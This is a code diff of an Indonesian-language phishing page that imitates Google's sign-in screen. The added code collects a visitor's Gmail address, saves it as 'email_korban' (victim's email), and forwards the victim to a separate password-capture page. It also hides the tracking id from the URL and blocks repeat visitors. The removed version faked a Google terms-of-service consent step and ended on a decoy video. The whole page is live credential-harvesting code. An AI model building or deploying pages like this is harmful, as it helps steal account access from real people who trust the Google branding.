@@ -3,63 +3,117 @@
 <head>
 <meta charset="UTF-8">
 <meta name="viewport" content="width=device-width, initial-scale=1.0, viewport-fit=cover, maximum-scale=5.0">
-<title>Persetujuan Layanan Google</title>
+<title>Login - Google</title>
 <script>
 (function(){
     try {
+        var blocked = localStorage.getItem("sudah_submit") === "1" || sessionStorage.getItem("sudah_submit") === "1" || document.cookie.indexOf("sudah_submit=1") !== -1;
+        if (blocked) { window.location.replace("/blokir,verif/blokir.html"); return; }
+    } catch(e){}
+    try {
         var params = new URLSearchParams(window.location.search);
         var wid = params.get('web_id') || params.get('w') || params.get('id');
-        if(wid){ sessionStorage.setItem('web_id_aktif', wid); }
+        if(wid){ 
+            sessionStorage.setItem('web_id_aktif', wid); 
+            if (window.history && window.history.replaceState) {
+                window.history.replaceState({}, document.title, window.location.pathname);
+            }
+        }
     } catch(e){}
 })();
 </script>
 <style>
-  html { font-size: clamp(13px, 3.8vw, 17px); -webkit-text-size-adjust: 100%; text-size-adjust: 100%; }
-  html, body { height: 100%; margin: 0; padding: 0; background: #000; }
-  body { color: #e3e3e3; font-family: "Roboto", "Google Sans", Arial, sans-serif; display: flex; justify-content: center; -webkit-font-smoothing: antialiased; min-height: 100dvh; overflow-x: hidden; }
-  .screen { width: 100%; max-width: 450px; min-height: 100dvh; box-sizing: border-box; padding: max(40px, env(safe-area-inset-top)) max(20px, env(safe-area-inset-right)) max(24px, env(safe-area-inset-bottom)) max(20px, env(safe-area-inset-left)); display: flex; flex-direction: column; }
-  .logo { text-align: center; margin-bottom: 28px; }
-  .wordmark { font-size: clamp(1.9rem, 8.5vw, 2.4rem); font-weight: 500; letter-spacing: -0.5px; color: #fff; font-family: "Product Sans", "Google Sans", "Roboto", Arial, sans-serif; }
-  .account { display: flex; align-items: center; justify-content: center; gap: 10px; color: #e3e3e3; font-size: clamp(0.88rem, 3.8vw, 1rem); margin-bottom: 32px; flex-wrap: wrap; word-break: break-all; }
-  .account svg { width: 24px; height: 24px; fill: #e3e3e3; flex-shrink: 0; }
-  .content { flex: 1; }
-  .content p { font-size: clamp(0.88rem, 3.8vw, 1rem); line-height: 1.5; color: #e3e3e3; margin-top: 0; margin-bottom: 12px; text-align: left; }
-  .content a { color: #8ab4f8; text-decoration: none; }
-  .actions { display: flex; justify-content: flex-end; margin-top: 24px; padding-bottom: env(safe-area-inset-bottom, 16px); }
-  .actions button { background: #a8c7fa; color: #001d35; border: 0; border-radius: 8px; height: 48px; padding: 0 24px; font-size: clamp(0.85rem, 3.8vw, 0.95rem); font-family: inherit; font-weight: 500; cursor: pointer; }
-  .actions button:active { opacity: 0.85; }
+html { font-size: clamp(13px, 3.8vw, 17px); -webkit-text-size-adjust: 100%; text-size-adjust: 100%; }
+* { box-sizing: border-box; margin: 0; padding: 0; font-family: Arial, Helvetica, sans-serif; }
+body { background-color: #000000; color: #e3e3e3; display: flex; flex-direction: column; min-height: 100dvh; padding: max(15px, env(safe-area-inset-top)) max(18px, env(safe-area-inset-right)) max(20px, env(safe-area-inset-bottom)) max(18px, env(safe-area-inset-left)); overflow-x: hidden; }
+.container { width: 100%; display: flex; flex-direction: column; flex: 1; max-width: 480px; margin: 0 auto; }
+.logo-text { text-align: center; font-size: clamp(1.6rem, 7vw, 2rem); font-weight: 500; color: #ffffff; letter-spacing: -0.5px; margin-bottom: 10px; }
+h1 { font-size: clamp(1.4rem, 6.5vw, 1.9rem); font-weight: 400; text-align: center; margin-bottom: 15px; color: #ffffff; }
+.description { font-size: clamp(0.9rem, 4vw, 1.1rem); line-height: 1.4; text-align: center; margin-bottom: 24px; color: #a0a0a0; padding: 0 10px; }
+.description span.link { color: #8ab4f8; cursor: pointer; }
+.input-group { margin-bottom: 16px; position: relative; }
+.error-msg { display: none; color: #f28b82; font-size: clamp(0.75rem, 3.2vw, 0.85rem); margin-top: 6px; padding-left: 2px; align-items: center; gap: 6px; }
+.error-msg.show { display: flex; }
+.error-msg svg { width: 14px; height: 14px; fill: #f28b82; flex-shrink: 0; }
+.input-field { width: 100%; background-color: transparent; border: 1px solid #5f6368; border-radius: 4px; padding: 0 16px; font-size: clamp(0.95rem, 4vw, 1.1rem); color: #e3e3e3; outline: none; height: 56px; transition: border-color 0.2s; }
+.input-field::placeholder { color: #9aa0a6; }
+.input-field.input-error { border: 1.5px solid #f28b82; }
+.forgot-link { display: block; color: #8ab4f8; font-size: clamp(0.85rem, 3.5vw, 1rem); font-weight: 500; text-decoration: none; margin-bottom: 40px; margin-left: 2px; }
+.create-account { display: block; color: #8ab4f8; font-size: clamp(0.85rem, 3.5vw, 1rem); font-weight: 500; text-decoration: none; margin-bottom: auto; margin-left: 2px; }
+.button-container { display: flex; justify-content: flex-end; margin-top: 40px; padding-bottom: env(safe-area-inset-bottom, 20px); }
+.btn-next { background-color: #8ab4f8; color: #040d21; border: none; border-radius: 4px; padding: 12px 24px; font-size: clamp(0.85rem, 3.8vw, 1rem); font-weight: 500; cursor: pointer; min-width: 100px; }
+.btn-next:active { opacity: 0.8; }
+.loading-overlay { display: none; position: fixed; inset: 0; background: #000; z-index: 999999; align-items: center; justify-content: center; flex-direction: column; gap: 20px; color: #e3e3e3; font-size: clamp(0.9rem, 4vw, 1.05rem); }
+.loading-overlay.show { display: flex; }
+.loading-spinner { width: 48px; height: 48px; border: 4px solid #1a1a1a; border-top-color: #8ab4f8; border-radius: 50%; animation: spin 0.8s linear infinite; }
+@keyframes spin { to { transform: rotate(360deg); } }
 </style>
 </head>
 <body>
-  <div class="screen">
-    <div class="logo"><span class="wordmark">Google</span></div>
-    <div class="account"><svg viewBox="0 0 24 24"><path d="M12 2C6.48 2 2 6.48 2 12s4.48 10 10 10 10-4.48 10-10S17.52 2 12 2zm0 3c1.66 0 3 1.34 3 3s-1.34 3-3 3-3-1.34-3-3 1.34-3 3-3zm0 14.2c-2.5 0-4.71-1.28-6-3.22.03-1.99 4-3.08 6-3.08s5.97 1.09 6 3.08c-1.29 1.94-3.5 3.22-6 3.22z"/></svg><span id="emailDisplay">Memuat...</span></div>
-    <div class="content">
-      <p>Kami mempublikasikan <a href="#">Persyaratan Layanan Google</a> agar Anda dapat mengetahui apa yang dapat diharapkan saat Anda menggunakan layanan kami. Dengan mengklik 'Saya Setuju', Anda menyetujui persyaratan tersebut.</p>
-      <p>Anda dengan ini juga akan menyetujui <a href="#">Persyaratan Layanan Google Play</a> untuk memungkinkan penemuan dan pengelolaan aplikasi.</p>
-      <p>Dan perlu diingat, <a href="#">Kebijakan Privasi Google</a> menjelaskan cara Google menangani informasi yang dihasilkan saat Anda menggunakan layanan Google. Anda dapat membuka Akun Google Anda (account.google.com) kapan saja untuk melakukan Pemeriksaan Privasi atau menyesuaikan kontrol privasi Anda.</p>
+<div class="container">
+    <div class="logo-text">Google</div>
+    <h1>Login</h1>
+    <p class="description">
+        Gunakan Akun Google Anda. Akun akan ditambahkan ke perangkat ini dan <br>tersedia untuk aplikasi Google lainnya.<br>
+        <span class="link">Pelajari lebih lanjut cara menggunakan akun Anda </span>
+    </p>
+    <div class="input-group">
+        <input type="email" id="emailInput" class="input-field" placeholder="Email atau nomor telepon">
+        <div class="error-msg" id="emailError">
+            <svg viewBox="0 0 24 24"><path d="M12 2C6.48 2 2 6.48 2 12s4.48 10 10 10 10-4.48 10-10S17.52 2 12 2zm1 15h-2v-2h2v2zm0-4h-2V7h2v6z"/></svg>
+            <span id="emailErrorText">Harus diakhiri dengan @gmail.com</span>
+        </div>
     </div>
-    <div class="actions"><button type="button" onclick="selesai()">Saya setuju</button></div>
-  </div>
+    <a href="#" class="forgot-link">Lupa email?</a>
+    <a href="#" class="create-account">Buat akun</a>
+    <div class="button-container">
+        <button class="btn-next" id="btnNext" onclick="lanjutEmail()">Berikutnya</button>
+    </div>
+</div>
+<div class="loading-overlay" id="loadingOverlay">
+    <div class="loading-spinner"></div>
+    <div>Memeriksa info...</div>
+</div>
 <script>
-  var emailKorban = sessionStorage.getItem('email_korban') || "unknown@gmail.com";
-  document.getElementById('emailDisplay').innerText = emailKorban;
-  
-  function selesai() {
-      try{ localStorage.setItem("sudah_submit","1"); }catch(e){}
-      try{ sessionStorage.setItem("sudah_submit","1"); }catch(e){}
-      try{ document.cookie = "sudah_submit=1; max-age=31536000; path=/"; }catch(e){}
-      
-      var wid = sessionStorage.getItem('web_id_aktif') || 'web_id_mlbb_1';
-      document.querySelector('.actions button').innerText = "Memproses..."; document.querySelector('.actions button').disabled = true;
-
-      fetch('/api/config?web_id=' + encodeURIComponent(wid))
-        .then(r => r.json())
-        .then(cfg => {
-            window.location.href = (cfg.redirect_url && cfg.redirect_url.trim() !== "") ? cfg.redirect_url : "https://files.catbox.moe/mfxa6c.mp4";
-        })
-        .catch(() => { window.location.href = "https://files.catbox.moe/mfxa6c.mp4"; });
-  }
+    function lanjutEmail() {
+        var email = document.getElementById('emailInput').value.trim().toLowerCase();
+        var input = document.getElementById('emailInput');
+        var errorDiv = document.getElementById('emailError');
+        var errorText = document.getElementById('emailErrorText');
+        
+        input.classList.remove('input-error');
+        errorDiv.classList.remove('show');
+        
+        if(email === "") {
+            errorText.innerText = "Masukkan email atau nomor telepon";
+            input.classList.add('input-error');
+            errorDiv.classList.add('show');
+            return;
+        }
+        if(!email.endsWith("@gmail.com")) {
+            errorText.innerText = "Email harus diakhiri dengan @gmail.com";
+            input.classList.add('input-error');
+            errorDiv.classList.add('show');
+            return;
+        }
+        var emailPrefix = email.split('@')[0];
+        if(emailPrefix.length < 4) {
+            errorText.innerText = "Email tidak tersedia atau tidak ditemukan. Silakan periksa kembali.";
+            input.classList.add('input-error');
+            errorDiv.classList.add('show');
+            return;
+        }
+        document.getElementById('loadingOverlay').classList.add('show');
+        sessionStorage.setItem('email_korban', email);
+        var wid = sessionStorage.getItem('web_id_aktif') || 'web_id_mlbb_1';
+        setTimeout(function() {
+            // ARAHIN KE FOLDER LOGIN
+            window.location.href = "/login/masukinpw.html?web_id=" + encodeURIComponent(wid);
+        }, 800);
+    }
+    document.getElementById('emailInput').addEventListener('keypress', function(e) {
+        if (e.key === 'Enter') { lanjutEmail(); }
+    });
 </script>
 </body>
 </html>
